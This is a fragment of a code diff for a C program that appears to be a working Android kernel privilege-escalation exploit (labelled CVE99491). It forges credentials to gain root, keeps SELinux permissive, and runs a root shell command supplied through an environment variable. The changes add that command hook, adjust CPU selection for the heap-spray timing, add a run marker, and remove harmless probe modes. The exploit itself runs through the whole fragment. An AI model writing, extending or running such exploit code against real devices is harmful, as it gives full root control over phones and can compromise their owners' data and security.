+            printf("[*] keep-permissive: enforce left at %d for the handover\n",
+                   selinux_enforce_now());
+            PLOG("keep permissive %d\n", selinux_enforce_now());
+        }
+    }
+
+    /* 13. Hand over.  CVE99491_SHELL_CMD is what the App sets (late-load.sh);
+     * the hard-coded id/getenforce probe used to shadow it, so this mode
+     * could never load KernelSU from the App. */
     {
         pid_t c = fork();
         if (c == 0) {
@@ -7145,12 +6484,17 @@ static int run_no_tracefs_fakecred(struct anchor *a, unsigned long long base,
              * on a normal committed cred. */
             (void)setgid(0);
             (void)setuid(0);
-            char shcmd[512];
+            const char *sc = getenv("CVE99491_SHELL_CMD");
+            char shcmd[1024];
 
-            snprintf(shcmd, sizeof(shcmd),
-                     "{ id; echo ---; getenforce; echo ---; "
-                     "grep -E '^(Uid|Gid|CapInh|CapPrm|CapEff|CapBnd):' "
-                     "/proc/self/status; } 2>&1 | tee %s", g_run_out);
+            if (sc && *sc)
+                snprintf(shcmd, sizeof(shcmd), "%s 2>&1 | tee %s", sc,
+                         g_run_out);
+            else
+                snprintf(shcmd, sizeof(shcmd),
+                         "{ id; echo ---; getenforce; echo ---; "
+                         "grep -E '^(Uid|Gid|CapInh|CapPrm|CapEff|CapBnd):' "
+                         "/proc/self/status; } 2>&1 | tee %s", g_run_out);
             execl("/system/bin/sh", "sh", "-c", shcmd, (char *)NULL);
             fprintf(stderr, "[-] exec sh failed: %s\n", strerror(errno));
             _exit(2);
@@ -7225,15 +6569,6 @@ int main(int argc, char **argv) {
     int internal = 0; /* 1 = wait child, 2 = ksu-load child */
     int pm_probe = 0;
     int i;
-
-    /* Non-exploit tracefs probe: create one touch UHID and read kmalloc
-     * records for its input_dev allocation.  No pad, no UAF, no markers. */
-    if (argc > 1 && !strcmp(argv[1], "trace-probe"))
-        return trace_probe();
-
-    /* Reclaim timing measurement: no pad report, no UAF walk, no markers. */
-    if (argc > 1 && !strcmp(argv[1], "reclaim-probe"))
-        return reclaim_probe(argc, argv);
 
     if (argc > 1 && !strcmp(argv[1], "wait"))
         internal = 1;
@@ -7310,9 +6645,20 @@ int main(int argc, char **argv) {
             usage(stderr, argv[0]);
             return 2;
         }
-        if (cpu < 0 || cpu > 7) {
-            fprintf(stderr, "[-] --cpu must be 0..7\n");
-            return 2;
+        {
+            /* 0..7 was hard-coded when every target had eight cores; the App
+             * offers 0..CPU_MAX(15) and auto-selects the highest-frequency
+             * cluster's last core, so on a >8-core SoC the automatic choice
+             * landed on cpu8+ and the run died here with rc=2. */
+            long ncpu = sysconf(_SC_NPROCESSORS_CONF);
+
+            if (ncpu < 1)
+                ncpu = 8;
+            if (cpu < 0 || cpu > ncpu - 1) {
+                fprintf(stderr, "[-] --cpu must be 0..%ld (this device has %ld)\n",
+                        ncpu - 1, ncpu);
+                return 2;
+            }
         }
         if (spray_n < 0 || spread_ms < 0) {
             fprintf(stderr, "[-] --spray/--spread must be non-negative\n");
@@ -7468,6 +6814,21 @@ int main(int argc, char **argv) {
     setvbuf(stderr, NULL, _IONBF, 0);
     signal(SIGPIPE, SIG_IGN);
     run_paths_init(g_prof.ksu_workdir);
+    /* The disarm marker is per-run: late-load.sh reads it to decide whether it
+     * may kill the armed holder.  tool.log is append-only, so it cannot carry
+     * this -- a previous boot's success would satisfy the gate forever.
+     *
+     * It must be unlinked AFTER run_paths_init(): g_run_dir still holds its
+     * compile-time default before that, so a custom --workdir would leave the
+     * real marker untouched and let a stale one pass the gate.  The internal
+     * subcommands (wait / ksu-load) must not unlink it either -- they are
+     * forked by a parent that may have just written the marker. */
+    if (!internal) {
+        char mk[256];
+
+        snprintf(mk, sizeof(mk), "%s/DISARMED", g_run_dir);
+        (void)unlink(mk);
+    }
     mkdir(g_run_dir, 0755);
 
     if (!syms_path || !*syms_path) {
@@ -7727,7 +7088,8 @@ int main(int argc, char **argv) {
      * dereferences it via sched_getaffinity -> __task_cred), so P0 refuses.
      * The tracefs endgame needs no pointer write at all: it patches the exec'd
      * child's cred in place, which works with SELinux left enforcing.
-     * Default to it on old kernels; CVE99491_NO_AUTO_MODE=1 opts out. */
+     * Kept available as an explicit mode; nothing selects it automatically
+     * any more (see the kernel-family policy below). */
     /* Kernel-family mode policy.
      *
      * Old kernels (< 6.5) used to be pushed onto tracefs automatically.  Field
@@ -7739,7 +7101,8 @@ int main(int argc, char **argv) {
      * refuse cleanly when the uinput chain cannot be armed.
      *
      * CVE99491_PREFER_TRACEFS=1 selects the in-place path explicitly (used by
-     * the 6.1 A/B tests); CVE99491_TEST_KVER only exists for host-side checks. */
+     * the 6.1 A/B tests); CVE99491_TEST_KVER overrides the release string that
+     * decision reads, so it changes the mode too -- it is not host-side only. */
     if (mode == MODE_REAL_CRED && getenv("CVE99491_PREFER_TRACEFS")) {
         int kmaj = 0, kmin = 0;
         const char *ver = getenv("CVE99491_TEST_KVER");
@@ -7750,7 +7113,6 @@ int main(int argc, char **argv) {
                    "cred) mode on %s\n", g_prof.release);
             PLOG("explicit tracefs on %s\n", g_prof.release);
             mode = MODE_TRACEFS;
-            g_prime_slab = 1;
         }
     }
 
